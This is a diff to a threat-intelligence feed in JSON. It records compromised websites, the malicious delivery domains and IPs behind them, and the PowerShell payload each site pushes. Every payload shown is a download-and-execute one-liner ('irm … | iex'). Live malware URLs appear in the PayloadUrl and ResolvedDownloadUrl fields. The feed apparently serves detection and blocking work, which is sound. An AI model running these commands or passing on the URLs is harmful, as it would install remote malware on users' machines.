@@ -1,5 +1,43 @@
 [
   {
+    "UrlDomain": "igamingukraine.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/o-r3Ob5c-is157_u=49e7b675a16ea811"
+    ],
+    "IP": [
+      "66.29.148.12"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/o-r3Ob5c-is157_u=49e7b675a16ea811' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/o-r3Ob5c-is157_u=49e7b675a16ea811"
+    ],
+    "ReportId": "cmxs8he5x05nt0oml2lhm2bg4",
+    "ScannedAt": "2026-12-18T00:12:08.364000+00:00"
+  },
+  {
+    "UrlDomain": "www.trailblazersengineers.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a"
+    ],
+    "ReportId": "cmxs8h1oh05my0omlwqnr0l6f",
+    "ScannedAt": "2026-12-18T00:11:52.188000+00:00"
+  },
+  {
     "UrlDomain": "mobius.pe",
     "DeliveryUrl": [
       "prediyama.icu"
@@ -8555,27 +8593,5 @@
     ],
     "ReportId": "cmxgw6lxv04400omlz0bn4amt",
     "ScannedAt": "2026-12-10T01:42:21.871000+00:00"
-  },
-  {
-    "UrlDomain": "jamibo.nl",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "193.141.3.67"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxgt2fkh00wd0omlel44qw6s",
-    "ScannedAt": "2026-12-10T00:15:08.189000+00:00"
   }
 ]
